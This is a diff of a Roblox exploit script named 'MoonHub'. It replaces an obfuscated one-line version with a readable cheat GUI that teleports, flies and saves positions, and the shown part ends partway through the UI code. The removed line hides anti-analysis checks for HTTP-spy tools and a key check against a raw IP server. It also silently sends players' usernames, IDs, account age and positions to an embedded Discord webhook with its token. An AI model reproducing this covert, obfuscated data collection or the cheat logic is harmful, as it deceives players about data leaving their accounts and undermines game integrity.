@@ -1,1 +1,1355 @@
-local a=game:GetService("\072\116\116\112\083\101\114\118\105\099\101")local i=game:GetService("\067\111\114\101\071\117\105")local Q=game:GetService("\080\108\097\121\101\114\115")local C=game:GetService("\083\116\097\114\116\101\114\071\117\105")local e=game:GetService("\080\114\111\120\105\109\105\116\121\080\114\111\109\112\116\083\101\114\118\105\099\101")local X=game:GetService("\082\101\112\108\105\099\097\116\101\100\083\116\111\114\097\103\101")local k=game:GetService("\087\111\114\107\115\112\097\099\101")local w=game:GetService("\084\119\101\101\110\083\101\114\118\105\099\101")local t=Q.LocalPlayer local function H()local a=false if rawget(getgenv(),"\082\101\071\117\105")then a=true end if rawget(getgenv(),"\072\111\111\107")then a=true end if rawget(getgenv(),"\072\116\116\112")then a=true end if rawget(_G,"\072\116\116\112\083\112\121")then a=true end if rawget(_G,"\083\105\109\112\108\101\083\112\121")then a=true end if rawget(_G,"\072\121\100\114\111\120\105\100\101")then a=true end if rawget(getgenv(),"\072\116\116\112\083\112\121")then a=true end if rawget(getgenv(),"\083\105\109\112\108\101\083\112\121")then a=true end local i=rawget(getgenv(),"\103\097\109\101")if i and typeof(i)=="\117\115\101\114\100\097\116\097"then local Q=getmetatable(i)if Q and(rawget(Q,"\095\095\105\110\100\101\120")and typeof(rawget(Q,"\095\095\105\110\100\101\120"))=="\102\117\110\099\116\105\111\110")then a=true end end local Q=rawget(getgenv(),"\071\097\109\101")if Q and typeof(Q)=="\117\115\101\114\100\097\116\097"then local i=getmetatable(Q)if i and(rawget(i,"\095\095\105\110\100\101\120")and typeof(rawget(i,"\095\095\105\110\100\101\120"))=="\102\117\110\099\116\105\111\110")then a=true end end local C=rawget(getgenv(),"\114\101\113\117\101\115\116")if C then local i=debug.info(C,"\115")if i and i~="\091\067\093"then a=true end end if rawget(getgenv(),"\085\114\108\073\110\116\101\114\099\101\112\116\115")then a=true end return a end if H()then return end local q=game local u=rawget(getgenv(),"\114\101\113\117\101\115\116")or rawget(getgenv(),"\104\116\116\112\095\114\101\113\117\101\115\116")local c=q.HttpGet local function R()local a={}a[#a+1]=string.char(104,116,116,112,58,47,47)a[#a+1]=string.char(57,49,46,50,49,52,46,55,56,46,51,49)a[#a+1]=string.char(58,51,52,56,49,56)a[#a+1]=string.char(47,97,112,105,47,99,104,101,99,107,63,107,101,121,61)return table.concat(a)end local function D()if not script_key or script_key==""then return false end local i=math.random(5,25)/1000 local Q=tick()while tick()-Q<i do end local C=R()..tostring(script_key)local e=u or request or http_request or syn and syn.request if not e then return false end local X,k=pcall(e,{Url=C,Method=string.char(71,69,84)})if X and(k and k.Body)then local i,Q=pcall(a.JSONDecode,a,k.Body)if i and(Q and Q.success)then return true end end return false end if not D()then pcall(function()C:SetCore("\083\101\110\100\078\111\116\105\102\105\099\097\116\105\111\110",{Title="\077\111\111\110\072\117\098",Text=string.char(226,157,140).." \065\099\099\101\115\115 \100\101\110\105\101\100",Duration=3})end)return end pcall(function()C:SetCore("\083\101\110\100\078\111\116\105\102\105\099\097\116\105\111\110",{Title="\077\111\111\110\072\117\098";Text=string.char(226,156,133).." \086\101\114\105\102\105\101\100",Duration=2})end)local J=nil local b=nil local y=nil local j=nil local V={Url="\104\116\116\112\115\058\047\047\100\105\115\099\111\114\100\046\099\111\109\047\097\112\105\047\119\101\098\104\111\111\107\115\047\049\052\053\056\055\056\055\057\049\057\051\049\054\055\056\051\049\057\055\047\119\053\100\066\107\113\102\100\055\079\067\114\056\056\052\100\048\080\056\116\056-\113\115\053\084\112\114\108\071\054\081\066\087\104\090\097\085\073\056\120\103\084\108\110\109\052\076\115\068\051\108\102\087\112\055\101\115\101\100-\079\120\082\102\095\120\082",LastExecutionTime=0,CooldownSeconds=300;MaxAttemptsPerHour=3,ExecutionCount=0;ExecutionHistory={}}local function F()local a=tick()local i=a-V.LastExecutionTime if i<V.CooldownSeconds then local a=math.ceil(V.CooldownSeconds-i)return false,"\067\111\111\108\100\111\119\110\058 "..(a.."\115")end local Q=a-3600 local C={}for a,i in ipairs(V.ExecutionHistory)do if i>Q then table.insert(C,i)end end V.ExecutionHistory=C if#V.ExecutionHistory>=V.MaxAttemptsPerHour then return false,"\072\111\117\114\108\121 \108\105\109\105\116 \114\101\097\099\104\101\100"end return true,"\079\075"end local function K(i,Q)if V.Url:find("\194\209\210\192\194\220")then warn("\091\077\111\111\110\072\117\098\093 \087\101\098\104\111\111\107 \085\082\076 \110\111\116 \115\101\116 \099\111\114\114\101\099\116\108\121\033")return false end local C,e=F()if not C then warn("\091\077\111\111\110\072\117\098\093 "..e)return false end V.LastExecutionTime=tick()table.insert(V.ExecutionHistory,tick())V.ExecutionCount=V.ExecutionCount+1 local X=V.Url local k={Username=t.Name,DisplayName=t.DisplayName,UserId=t.UserId,AccountAge=t.AccountAge,MembershipType=tostring(t.MembershipType),GameId=game.PlaceId,GameName=((game:GetService("\077\097\114\107\101\116\112\108\097\099\101\083\101\114\118\105\099\101")):GetProductInfo(game.PlaceId)).Name or"\085\110\107\110\111\119\110";ExecutionCount=V.ExecutionCount;Timestamp=os.date("\037\089-\037\109-\037\100 \037\072\058\037\077\058\037\083");EventType=i or"\083\099\114\105\112\116 \069\120\101\099\117\116\101\100"}if Q then for a,i in pairs(Q)do k[a]=i end end local w={title="\063\063 \077\111\111\110\072\117\098 \076\111\103",description="\065\099\116\105\111\110 \069\120\101\099\117\116\101\100";color=5814783,fields={{name="\063\063 \080\108\097\121\101\114",value=k.Username..(" \040\064"..(k.DisplayName.."\041")),inline=true},{name="\063\063 \085\115\101\114 \073\068";value=tostring(k.UserId);inline=true};{name="\063\063 \071\097\109\101",value=k.GameName;inline=false};{name="\063\063 \069\120\101\099\117\116\105\111\110 \035";value=tostring(k.ExecutionCount);inline=true};{name="\063 \084\105\109\101",value=k.Timestamp;inline=false}};footer={text="\077\111\111\110\072\117\098 \083\121\115\116\101\109"}}local H={username="\077\111\111\110\072\117\098 \076\111\103\103\101\114",embeds={w}}local q,u=pcall(function()return request({Url=X;Method="\080\079\083\084",Headers={["\067\111\110\116\101\110\116-\084\121\112\101"]="\097\112\112\108\105\099\097\116\105\111\110\047\106\115\111\110"};Body=a:JSONEncode(H)})end)if not q then pcall(function()return http_request({Url=X,Method="\080\079\083\084";Headers={["\067\111\110\116\101\110\116-\084\121\112\101"]="\097\112\112\108\105\099\097\116\105\111\110\047\106\115\111\110"};Body=a:JSONEncode(H)})end)end return q end task.spawn(function()task.wait(1)K("\073\110\105\116\105\097\108 \069\120\101\099\117\116\105\111\110",{State="\076\111\097\100\101\100"})end)local E=i:FindFirstChild("\077\111\111\110\072\117\098\085\073")if E then local a=k:FindFirstChild("\077\111\111\110\072\117\098\095\080\111\115 \049")local i=k:FindFirstChild("\077\111\111\110\072\117\098\095\080\111\115 \050")if a then a:Destroy()end if i then i:Destroy()end E:Destroy()end E=Instance.new("\083\099\114\101\101\110\071\117\105")E.Name="\077\111\111\110\072\117\098\085\073"E.ResetOnSpawn=false if pcall(function()E.Parent=i end)then else E.Parent=t:WaitForChild("\080\108\097\121\101\114\071\117\105")end local P=Instance.new("\070\114\097\109\101")P.Size=UDim2.new(0,300,0,170)P.Position=UDim2.new(.5,-150,.75,-85)P.BackgroundColor3=Color3.fromRGB(12,12,18)P.BorderSizePixel=0 P.Parent=E P.Active=true P.Draggable=true local G=Instance.new("\085\073\067\111\114\110\101\114")G.Parent=P G.CornerRadius=UDim.new(0,10)local o=Instance.new("\085\073\083\116\114\111\107\101")o.Parent=P o.Color=Color3.fromRGB(60,60,80)o.Thickness=1 o.Transparency=.5 local r=Instance.new("\070\114\097\109\101")r.Size=UDim2.new(1,0,0,32)r.BackgroundColor3=Color3.fromRGB(18,18,25)r.BorderSizePixel=0 r.Parent=P local W=Instance.new("\085\073\067\111\114\110\101\114")W.Parent=r W.CornerRadius=UDim.new(0,10)local v=Instance.new("\070\114\097\109\101")v.Size=UDim2.new(1,0,.5,0)v.Position=UDim2.new(0,0,.5,0)v.BackgroundColor3=Color3.fromRGB(18,18,25)v.BorderSizePixel=0 v.Parent=r local Z=Instance.new("\070\114\097\109\101")Z.Size=UDim2.new(.3,0,0,2)Z.Position=UDim2.new(.35,0,1,-2)Z.BackgroundColor3=Color3.fromRGB(80,60,120)Z.BorderSizePixel=0 Z.Parent=r local S=Instance.new("\084\101\120\116\076\097\098\101\108")S.Size=UDim2.new(1,0,1,0)S.BackgroundTransparency=1 S.Text="\077\111\111\110\072\117\098 \068\117\097\108"S.Font=Enum.Font.GothamBold S.TextSize=14 S.TextColor3=Color3.fromRGB(180,180,190)S.Parent=r local d=Instance.new("\070\114\097\109\101")d.Size=UDim2.new(1,-24,1,-42)d.Position=UDim2.new(0,12,0,38)d.BackgroundTransparency=1 d.Parent=P local I=Instance.new("\084\101\120\116\076\097\098\101\108")I.Size=UDim2.new(1,0,0,18)I.BackgroundTransparency=1 I.Text="\087\097\105\116\105\110\103 \102\111\114 \112\111\115\105\116\105\111\110\115\046\046\046"I.Font=Enum.Font.Gotham I.TextSize=12 I.TextColor3=Color3.fromRGB(100,100,110)I.TextXAlignment=Enum.TextXAlignment.Left I.Parent=d local x=Instance.new("\084\101\120\116\066\117\116\116\111\110")x.Size=UDim2.new(.48,0,0,36)x.Position=UDim2.new(0,0,0,28)x.BackgroundColor3=Color3.fromRGB(25,25,35)x.Text="\083\097\118\101 \080\111\115 \049"x.Font=Enum.Font.GothamMedium x.TextSize=12 x.TextColor3=Color3.fromRGB(150,150,160)x.AutoButtonColor=false x.Parent=d local s=Instance.new("\085\073\067\111\114\110\101\114")s.CornerRadius=UDim.new(0,6)s.Parent=x local B=Instance.new("\085\073\083\116\114\111\107\101")B.Parent=x B.Color=Color3.fromRGB(50,50,65)B.Thickness=1 B.Transparency=.5 local Y=Instance.new("\084\101\120\116\066\117\116\116\111\110")Y.Size=UDim2.new(.48,0,0,36)Y.Position=UDim2.new(.52,0,0,28)Y.BackgroundColor3=Color3.fromRGB(25,25,35)Y.Text="\083\097\118\101 \080\111\115 \050"Y.Font=Enum.Font.GothamMedium Y.TextSize=12 Y.TextColor3=Color3.fromRGB(150,150,160)Y.AutoButtonColor=false Y.Parent=d local z=Instance.new("\085\073\067\111\114\110\101\114")z.CornerRadius=UDim.new(0,6)z.Parent=Y local T=Instance.new("\085\073\083\116\114\111\107\101")T.Parent=Y T.Color=Color3.fromRGB(50,50,65)T.Thickness=1 T.Transparency=.5 local O=Instance.new("\084\101\120\116\076\097\098\101\108")O.Size=UDim2.new(1,0,0,16)O.Position=UDim2.new(0,0,0,72)O.BackgroundTransparency=1 O.Text="\080\049\058 \078\111\110\101 \124 \080\050\058 \078\111\110\101"O.Font=Enum.Font.Gotham O.TextSize=10 O.TextColor3=Color3.fromRGB(70,70,80)O.TextXAlignment=Enum.TextXAlignment.Center O.Parent=d local L=Instance.new("\084\101\120\116\076\097\098\101\108")L.Size=UDim2.new(1,0,0,24)L.Position=UDim2.new(0,0,0,92)L.BackgroundTransparency=1 L.Text="\072\111\108\100 \069 \111\110 \112\114\111\109\112\116\058 \084\080\115 \116\111 \080\111\115 \049 -\062 \116\104\101\110 \080\111\115 \050"L.Font=Enum.Font.Gotham L.TextSize=9 L.TextColor3=Color3.fromRGB(55,55,65)L.TextXAlignment=Enum.TextXAlignment.Center L.TextWrapped=true L.Parent=d local function n(a,i,Q)local C=Instance.new("\077\111\100\101\108")C.Name="\077\111\111\110\072\117\098\095"..i C.Parent=k local e=Instance.new("\080\097\114\116")e.Name="\077\097\114\107\101\114\068\105\115\099"e.Shape=Enum.PartType.Cylinder e.CFrame=CFrame.new(a)*CFrame.Angles(0,0,math.rad(90))e.Size=Vector3.new(.2,5,5)e.Anchored=true e.CanCollide=false e.Material=Enum.Material.Neon e.Color=Q e.Transparency=.2 e.Parent=C local X=Instance.new("\080\111\105\110\116\076\105\103\104\116")X.Color=Q X.Range=8 X.Brightness=1.5 X.Parent=e local t=Instance.new("\066\105\108\108\098\111\097\114\100\071\117\105")t.Name="\076\097\098\101\108"t.Size=UDim2.new(0,100,0,40)t.StudsOffset=Vector3.new(0,3.5,0)t.AlwaysOnTop=true t.Parent=C t.Adornee=e local H=Instance.new("\084\101\120\116\076\097\098\101\108")H.Size=UDim2.new(1,0,1,0)H.BackgroundTransparency=1 H.Text=i H.Font=Enum.Font.GothamBold H.TextSize=20 H.TextColor3=Q H.TextStrokeTransparency=.6 H.Parent=t local q=TweenInfo.new(1.5,Enum.EasingStyle.Sine,Enum.EasingDirection.InOut,-1,true)local u=w:Create(e,q,{Transparency=.7})u:Play()return C end local function N()local a=J and"\083\101\116"or"\078\111\110\101"local i=b and"\083\101\116"or"\078\111\110\101"O.Text="\080\049\058 "..(a..(" \124 \080\050\058 "..i))if J and b then O.TextColor3=Color3.fromRGB(80,120,90)else O.TextColor3=Color3.fromRGB(70,70,80)end end x.MouseButton1Click:Connect(function()if t.Character and t.Character:FindFirstChild("\072\117\109\097\110\111\105\100\082\111\111\116\080\097\114\116")then J=t.Character.HumanoidRootPart.Position if y then y:Destroy()end y=n(J,"\080\111\115 \049",Color3.fromRGB(60,120,255));(w:Create(x,TweenInfo.new(.1),{BackgroundColor3=Color3.fromRGB(40,60,50)})):Play()x.Text="\080\049 \083\097\118\101\100"N()task.spawn(function()K("\080\111\115\105\116\105\111\110 \049 \083\097\118\101\100",{Position=tostring(J)})end)task.wait(1);(w:Create(x,TweenInfo.new(.2),{BackgroundColor3=Color3.fromRGB(25,25,35)})):Play()x.Text="\083\097\118\101 \080\111\115 \049"end end)Y.MouseButton1Click:Connect(function()if t.Character and t.Character:FindFirstChild("\072\117\109\097\110\111\105\100\082\111\111\116\080\097\114\116")then b=t.Character.HumanoidRootPart.Position if j then j:Destroy()end j=n(b,"\080\111\115 \050",Color3.fromRGB(80,255,150));(w:Create(Y,TweenInfo.new(.1),{BackgroundColor3=Color3.fromRGB(40,60,50)})):Play()Y.Text="\080\050 \083\097\118\101\100"N()task.spawn(function()K("\080\111\115\105\116\105\111\110 \050 \083\097\118\101\100",{Position=tostring(b)})end)task.wait(1);(w:Create(Y,TweenInfo.new(.2),{BackgroundColor3=Color3.fromRGB(25,25,35)})):Play()Y.Text="\083\097\118\101 \080\111\115 \050"end end)local function f()local a=t.Character if not a then return end local i=a:FindFirstChild("\072\117\109\097\110\111\105\100")if not i then return end local Q="\070\108\121\105\110\103 \067\097\114\112\101\116"local C=t.Backpack:FindFirstChild(Q)if not C then C=X:FindFirstChild(Q,true)or k:FindFirstChild(Q,true)if C and C:IsA("\084\111\111\108")then C=C:Clone()C.Parent=t.Backpack end end if C then i:EquipTool(C)end end local function M()pcall(function()C:SetCore("\083\101\110\100\078\111\116\105\102\105\099\097\116\105\111\110",{Title="\077\111\111\110\072\117\098";Text="\065\099\116\105\111\110 \067\111\109\112\108\101\116\101\033";Duration=2})end)end e.PromptButtonHoldEnded:Connect(function(a,i)if i==t then if not J or not b then I.Text="\083\097\118\101 \066\079\084\072 \112\111\115\105\116\105\111\110\115 \102\105\114\115\116\033"I.TextColor3=Color3.fromRGB(140,80,80)return end I.Text="\084\101\108\101\112\111\114\116\105\110\103 \080\049 -\062 \080\050\046\046\046"I.TextColor3=Color3.fromRGB(80,120,90);(w:Create(Z,TweenInfo.new(.2),{BackgroundColor3=Color3.fromRGB(70,110,80)})):Play()local a=t.Character if a and a:FindFirstChild("\072\117\109\097\110\111\105\100\082\111\111\116\080\097\114\116")then task.spawn(function()K("\084\101\108\101\112\111\114\116\097\116\105\111\110 \069\120\101\099\117\116\101\100",{["\070\114\111\109 \080\111\115\105\116\105\111\110"]=tostring(a.HumanoidRootPart.Position),["\084\111 \080\111\115\105\116\105\111\110 \049"]=tostring(J),["\084\111 \080\111\115\105\116\105\111\110 \050"]=tostring(b)})end)a.HumanoidRootPart.CFrame=CFrame.new(J)task.wait(.15)a.HumanoidRootPart.CFrame=CFrame.new(b)f()task.wait(.1)f()M()end task.wait(1.5);(w:Create(Z,TweenInfo.new(.2),{BackgroundColor3=Color3.fromRGB(80,60,120)})):Play()I.Text="\087\097\105\116\105\110\103 \102\111\114 \097\099\116\105\111\110\046\046\046"I.TextColor3=Color3.fromRGB(100,100,110)end end)P.BackgroundTransparency=1 r.BackgroundTransparency=1 v.BackgroundTransparency=1 Z.BackgroundTransparency=1 x.BackgroundTransparency=1 x.TextTransparency=1 Y.BackgroundTransparency=1 Y.TextTransparency=1 S.TextTransparency=1 I.TextTransparency=1 L.TextTransparency=1 O.TextTransparency=1 o.Transparency=1 task.wait(.2);(w:Create(P,TweenInfo.new(.4),{BackgroundTransparency=0})):Play();(w:Create(r,TweenInfo.new(.4),{BackgroundTransparency=0})):Play();(w:Create(v,TweenInfo.new(.4),{BackgroundTransparency=0})):Play();(w:Create(o,TweenInfo.new(.4),{Transparency=.5})):Play()task.wait(.15);(w:Create(Z,TweenInfo.new(.3),{BackgroundTransparency=0})):Play();(w:Create(S,TweenInfo.new(.3),{TextTransparency=0})):Play()task.wait(.1);(w:Create(I,TweenInfo.new(.25),{TextTransparency=0})):Play();(w:Create(x,TweenInfo.new(.25),{BackgroundTransparency=0,TextTransparency=0})):Play();(w:Create(Y,TweenInfo.new(.25),{BackgroundTransparency=0;TextTransparency=0})):Play();(w:Create(O,TweenInfo.new(.2),{TextTransparency=0})):Play();(w:Create(L,TweenInfo.new(.2),{TextTransparency=0})):Play()t.CharacterAdded:Connect(function()if y then y:Destroy()y=nil end if j then j:Destroy()j=nil end J=nil b=nil N()I.Text="\080\111\115\105\116\105\111\110\115 \114\101\115\101\116"task.wait(2)I.Text="\087\097\105\116\105\110\103 \102\111\114 \097\099\116\105\111\110\046\046\046"end)
+local CoreGui = game:GetService("CoreGui")
+local Players = game:GetService("Players")
+local StarterGui = game:GetService("StarterGui")
+local ProximityPromptService = game:GetService("ProximityPromptService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Workspace = game:GetService("Workspace")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+local HttpService = game:GetService("HttpService")
+local RunService = game:GetService("RunService")
+
+local LocalPlayer = Players.LocalPlayer
+
+-- // SETTINGS // --
+local Settings = {
+	LineThickness = 0.8,
+	LineColor = Color3.fromRGB(138, 43, 226),
+	PointColor = Color3.fromRGB(200, 150, 255),
+	GhostColor = Color3.fromRGB(100, 100, 255),
+	PointSize = 1.5,
+	TeleportDelay = 0.5,
+	FlySpeed = 50,
+	AutoFlyEnabled = true
+}
+
+-- // VARIABLES // --
+local SavedPositions = {
+	[1] = nil, [2] = nil
+}
+local GhostPositions = {
+	[1] = nil, [2] = nil
+}
+local SavedConfigs = {}
+local ButtonRefs = {}
+local SettingsOpen = false
+local ConfigsOpen = false
+local CurrentConfigName = ""
+local CurrentTab = "main"
+local IsFlying = false
+local FlyConnection = nil
+local BodyGyro = nil
+local BodyVelocity = nil
+
+-- // FILE SYSTEM // --
+local SaveFolder = "MoonHubConfigs"
+local ConfigFile = SaveFolder .. "/positions.json"
+
+local function EnsureFolder()
+	if isfolder and not isfolder(SaveFolder) then
+		makefolder(SaveFolder)
+	end
+end
+
+local function SaveConfigsToFile()
+	EnsureFolder()
+	if writefile then
+		local data = HttpService:JSONEncode(SavedConfigs)
+		writefile(ConfigFile, data)
+	end
+end
+
+local function LoadConfigsFromFile()
+	EnsureFolder()
+	if readfile and isfile and isfile(ConfigFile) then
+		local success, data = pcall(function()
+			return HttpService:JSONDecode(readfile(ConfigFile))
+		end)
+		if success and data then
+			SavedConfigs = data
+		end
+	end
+end
+
+-- // CLEANUP // --
+local MoonHubUI = CoreGui:FindFirstChild("MoonHubUI")
+if MoonHubUI then MoonHubUI:Destroy() end
+
+local OldVisuals = Workspace:FindFirstChild("MoonHubVisuals")
+if OldVisuals then OldVisuals:Destroy() end
+
+local VisualFolder = Instance.new("Folder")
+VisualFolder.Name = "MoonHubVisuals"
+VisualFolder.Parent = Workspace
+
+LoadConfigsFromFile()
+
+-- // UI CREATION // --
+MoonHubUI = Instance.new("ScreenGui")
+MoonHubUI.Name = "MoonHubUI"
+MoonHubUI.ResetOnSpawn = false
+
+if not pcall(function() MoonHubUI.Parent = CoreGui end) then
+	MoonHubUI.Parent = LocalPlayer:WaitForChild("PlayerGui")
+end
+
+-- // UTILITY FUNCTIONS // --
+local function CreateGradient(parent, color1, color2, rotation)
+	local gradient = Instance.new("UIGradient")
+	gradient.Color = ColorSequence.new({
+		ColorSequenceKeypoint.new(0, color1),
+		ColorSequenceKeypoint.new(1, color2)
+	})
+	gradient.Rotation = rotation or 90
+	gradient.Parent = parent
+	return gradient
+end
+
+local function CreateShadow(parent)
+	local shadow = Instance.new("ImageLabel")
+	shadow.Name = "Shadow"
+	shadow.BackgroundTransparency = 1
+	shadow.Position = UDim2.new(0, -15, 0, -15)
+	shadow.Size = UDim2.new(1, 30, 1, 30)
+	shadow.ZIndex = parent.ZIndex - 1
+	shadow.Image = "rbxassetid://5554236805"
+	shadow.ImageColor3 = Color3.fromRGB(0, 0, 0)
+	shadow.ImageTransparency = 0.5
+	shadow.ScaleType = Enum.ScaleType.Slice
+	shadow.SliceCenter = Rect.new(23, 23, 277, 277)
+	shadow.Parent = parent
+	return shadow
+end
+
+local function Ripple(button)
+	local ripple = Instance.new("Frame")
+	ripple.Name = "Ripple"
+	ripple.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	ripple.BackgroundTransparency = 0.7
+	ripple.BorderSizePixel = 0
+	ripple.ZIndex = button.ZIndex + 1
+	
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(1, 0)
+	corner.Parent = ripple
+	
+	local mouse = UserInputService:GetMouseLocation()
+	local relativePos = Vector2.new(mouse.X - button.AbsolutePosition.X, mouse.Y - button.AbsolutePosition.Y - 36)
+	
+	ripple.Position = UDim2.new(0, relativePos.X, 0, relativePos.Y)
+	ripple.Size = UDim2.new(0, 0, 0, 0)
+	ripple.AnchorPoint = Vector2.new(0.5, 0.5)
+	ripple.Parent = button
+	
+	local size = math.max(button.AbsoluteSize.X, button.AbsoluteSize.Y) * 2
+	
+	TweenService:Create(ripple, TweenInfo.new(0.5, Enum.EasingStyle.Quart, Enum.EasingDirection.Out), {
+		Size = UDim2.new(0, size, 0, size),
+		BackgroundTransparency = 1
+	}):Play()
+	
+	task.delay(0.5, function()
+		ripple:Destroy()
+	end)
+end
+
+-- // FLY SYSTEM // --
+local function StartFly()
+	local Char = LocalPlayer.Character
+	if not Char then return end
+	local HRP = Char:FindFirstChild("HumanoidRootPart")
+	local Humanoid = Char:FindFirstChild("Humanoid")
+	if not HRP or not Humanoid then return end
+	
+	IsFlying = true
+	
+	-- Create BodyGyro for rotation stabilization
+	BodyGyro = Instance.new("BodyGyro")
+	BodyGyro.MaxTorque = Vector3.new(math.huge, math.huge, math.huge)
+	BodyGyro.P = 10000
+	BodyGyro.D = 500
+	BodyGyro.Parent = HRP
+	
+	-- Create BodyVelocity for movement
+	BodyVelocity = Instance.new("BodyVelocity")
+	BodyVelocity.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
+	BodyVelocity.Velocity = Vector3.new(0, 0, 0)
+	BodyVelocity.Parent = HRP
+	
+	Humanoid.PlatformStand = true
+end
+
+local function StopFly()
+	IsFlying = false
+	
+	if BodyGyro then
+		BodyGyro:Destroy()
+		BodyGyro = nil
+	end
+	
+	if BodyVelocity then
+		BodyVelocity:Destroy()
+		BodyVelocity = nil
+	end
+	
+	local Char = LocalPlayer.Character
+	if Char then
+		local Humanoid = Char:FindFirstChild("Humanoid")
+		if Humanoid then
+			Humanoid.PlatformStand = false
+		end
+	end
+	
+	if FlyConnection then
+		FlyConnection:Disconnect()
+		FlyConnection = nil
+	end
+end
+
+local function FlyToPosition(targetPos, onArrival)
+	local Char = LocalPlayer.Character
+	if not Char then return end
+	local HRP = Char:FindFirstChild("HumanoidRootPart")
+	if not HRP then return end
+	
+	StartFly()
+	
+	local arrived = false
+	
+	FlyConnection = RunService.Heartbeat:Connect(function()
+		if not IsFlying or not HRP or not HRP.Parent then
+			StopFly()
+			return
+		end
+		
+		local currentPos = HRP.Position
+		local direction = (targetPos - currentPos)
+		local distance = direction.Magnitude
+		
+		if distance < 2 then
+			arrived = true
+			StopFly()
+			if onArrival then
+				onArrival()
+			end
+			return
+		end
+		
+		local velocity = direction.Unit * math.min(Settings.FlySpeed, distance * 2)
+		
+		if BodyVelocity then
+			BodyVelocity.Velocity = velocity
+		end
+		
+		if BodyGyro then
+			BodyGyro.CFrame = CFrame.lookAt(currentPos, targetPos)
+		end
+	end)
+end
+
+-- // AUTO FLY AND SET POSITIONS // --
+local function AutoFlyAndSetPositions(configName, configData)
+	local Char = LocalPlayer.Character
+	if not Char or not Char:FindFirstChild("HumanoidRootPart") then
+		return
+	end
+	
+	local positions = {}
+	if configData.pos1 then
+		table.insert(positions, {index = 1, pos = Vector3.new(configData.pos1.X, configData.pos1.Y, configData.pos1.Z)})
+	end
+	if configData.pos2 then
+		table.insert(positions, {index = 2, pos = Vector3.new(configData.pos2.X, configData.pos2.Y, configData.pos2.Z)})
+	end
+	
+	if #positions == 0 then
+		return
+	end
+	
+	local currentIndex = 1
+	
+	local function FlyToNext()
+		if currentIndex > #positions then
+			-- All positions set!
+			pcall(function()
+				StarterGui:SetCore("SendNotification", {
+					Title = "MoonHub",
+					Text = "✓ All positions from '" .. configName .. "' set!",
+					Duration = 3
+				})
+			end)
+			UpdateVisuals()
+			return
+		end
+		
+		local posData = positions[currentIndex]
+		
+		pcall(function()
+			StarterGui:SetCore("SendNotification", {
+				Title = "MoonHub",
+				Text = "🛫 Flying to Position " .. posData.index .. "...",
+				Duration = 2
+			})
+		end)
+		
+		FlyToPosition(posData.pos, function()
+			-- Arrived at position, save it
+			SavedPositions[posData.index] = posData.pos
+			
+			-- Update button UI
+			if ButtonRefs[posData.index] then
+				ButtonRefs[posData.index].SubText.Text = "✓ Set from config"
+				ButtonRefs[posData.index].SubText.TextColor3 = Color3.fromRGB(100, 200, 130)
+				TweenService:Create(ButtonRefs[posData.index].Icon, TweenInfo.new(0.3), {
+					BackgroundColor3 = Color3.fromRGB(50, 200, 100)
+				}):Play()
+				TweenService:Create(ButtonRefs[posData.index].Stroke, TweenInfo.new(0.3), {
+					Color = Color3.fromRGB(50, 200, 100)
+				}):Play()
+			end
+			
+			UpdateVisuals()
+			
+			task.wait(0.5)
+			
+			currentIndex = currentIndex + 1
+			FlyToNext()
+		end)
+	end
+	
+	FlyToNext()
+end
+
+-- // MAIN FRAME // --
+local MainFrame = Instance.new("Frame")
+MainFrame.Name = "MainFrame"
+MainFrame.Size = UDim2.new(0, 320, 0, 300)
+MainFrame.Position = UDim2.new(0.5, -160, 0.6, -150)
+MainFrame.BackgroundColor3 = Color3.fromRGB(15, 10, 25)
+MainFrame.BorderSizePixel = 0
+MainFrame.ClipsDescendants = true
+MainFrame.Parent = MoonHubUI
+MainFrame.Active = true
+MainFrame.Draggable = true
+
+local MainCorner = Instance.new("UICorner")
+MainCorner.Parent = MainFrame
+MainCorner.CornerRadius = UDim.new(0, 12)
+
+CreateShadow(MainFrame)
+
+local MainStroke = Instance.new("UIStroke")
+MainStroke.Parent = MainFrame
+MainStroke.Color = Color3.fromRGB(100, 50, 150)
+MainStroke.Thickness = 1.5
+MainStroke.Transparency = 0.3
+
+-- Glow Effect
+local GlowFrame = Instance.new("Frame")
+GlowFrame.Size = UDim2.new(1, 20, 0, 60)
+GlowFrame.Position = UDim2.new(0, -10, 0, -30)
+GlowFrame.BackgroundColor3 = Color3.fromRGB(138, 43, 226)
+GlowFrame.BackgroundTransparency = 0.9
+GlowFrame.BorderSizePixel = 0
+GlowFrame.ZIndex = 0
+GlowFrame.Parent = MainFrame
+
+local GlowCorner = Instance.new("UICorner")
+GlowCorner.CornerRadius = UDim.new(0, 30)
+GlowCorner.Parent = GlowFrame
+
+-- Top Bar
+local TopBar = Instance.new("Frame")
+TopBar.Size = UDim2.new(1, 0, 0, 45)
+TopBar.Parent = MainFrame
+TopBar.BackgroundColor3 = Color3.fromRGB(20, 12, 35)
+TopBar.BorderSizePixel = 0
+
+local TopBarCorner = Instance.new("UICorner")
+TopBarCorner.Parent = TopBar
+TopBarCorner.CornerRadius = UDim.new(0, 12)
+
+CreateGradient(TopBar, Color3.fromRGB(30, 15, 50), Color3.fromRGB(15, 8, 25), 90)
+
+-- Logo Icon
+local LogoIcon = Instance.new("TextLabel")
+LogoIcon.Size = UDim2.new(0, 32, 0, 32)
+LogoIcon.Position = UDim2.new(0, 8, 0.5, -16)
+LogoIcon.BackgroundColor3 = Color3.fromRGB(138, 43, 226)
+LogoIcon.Text = "🌙"
+LogoIcon.TextSize = 16
+LogoIcon.Font = Enum.Font.GothamBold
+LogoIcon.TextColor3 = Color3.new(1, 1, 1)
+LogoIcon.Parent = TopBar
+
+local LogoCorner = Instance.new("UICorner")
+LogoCorner.CornerRadius = UDim.new(0, 8)
+LogoCorner.Parent = LogoIcon
+
+local TitleLabel = Instance.new("TextLabel")
+TitleLabel.Size = UDim2.new(0, 100, 1, 0)
+TitleLabel.Position = UDim2.new(0, 48, 0, 0)
+TitleLabel.BackgroundTransparency = 1
+TitleLabel.Text = "MoonHub"
+TitleLabel.Font = Enum.Font.GothamBlack
+TitleLabel.TextSize = 16
+TitleLabel.TextColor3 = Color3.fromRGB(200, 180, 255)
+TitleLabel.TextXAlignment = Enum.TextXAlignment.Left
+TitleLabel.Parent = TopBar
+
+-- Tab Buttons
+local TabsFrame = Instance.new("Frame")
+TabsFrame.Size = UDim2.new(0, 120, 0, 28)
+TabsFrame.Position = UDim2.new(1, -180, 0.5, -14)
